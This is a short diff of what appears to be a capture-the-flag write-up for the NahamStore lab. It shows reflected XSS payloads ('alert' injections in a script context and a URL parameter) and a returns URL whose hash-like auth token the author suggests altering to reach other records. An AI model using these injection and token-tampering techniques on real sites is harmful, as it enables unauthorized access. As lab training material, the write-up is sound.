@@ -43,6 +43,10 @@ payload =>';alert(1);//
 
 <img width="1599" height="817" alt="5" src="https://github.com/user-attachments/assets/500ef48d-f468-4610-b8e3-a64267d184e5" />
 
+    http://nahamstore.thm/returns/12?auth=c20ad4d76fe97759aa27a0c99bff6710
+
+we need to change on letter and have same lenght for c20ad4d76fe97759aa27a0c99bff6710
+
 # 7
 
 http://nahamstore.thm/product?id=1&added=1&discount=%22onmouseover=%22alert(1)%22
